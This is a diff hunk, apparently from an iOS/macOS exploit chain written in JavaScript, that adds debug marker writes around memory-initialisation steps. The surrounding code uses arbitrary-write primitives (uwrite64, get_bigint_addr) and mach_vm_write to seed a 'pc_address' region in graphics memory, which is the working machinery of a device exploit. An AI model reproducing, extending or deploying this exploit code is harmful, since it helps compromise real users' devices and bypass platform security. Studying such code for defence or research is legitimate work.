@@ -984,9 +984,14 @@
     uwrite64(_marker_surface + 0x3F20n, pc_address);
     // PurpleGfxMem pages can't be written via user-space (memset_pattern8 hangs).
     // Use mach_vm_write (kernel-level) to initialize pc_address with random_marker.
+    uwrite64(_marker_surface + 0x3F08n, 0x4950576d31000000n); // "IPWm1\0\0" — before malloc
     let init_buf = malloc(pc_size);
+    uwrite64(_marker_surface + 0x3F08n, 0x4950576d32000000n); // "IPWm2\0\0" — after malloc
     memset_pattern8(init_buf, get_bigint_addr(random_marker), pc_size);
+    uwrite64(_marker_surface + 0x3F08n, 0x4950576d33000000n); // "IPWm3\0\0" — after memset
     let kr = mach_vm_write(mach_task_self(), pc_address, init_buf, pc_size);
+    uwrite64(_marker_surface + 0x3F08n, 0x4950576d34000000n); // "IPWm4\0\0" — after mach_vm_write
+    uwrite64(_marker_surface + 0x3F10n, kr);
     if (kr != KERN_SUCCESS) {
       LOG("[-] mach_vm_write to pc_address failed: " + kr.hex());
       exit(0n);
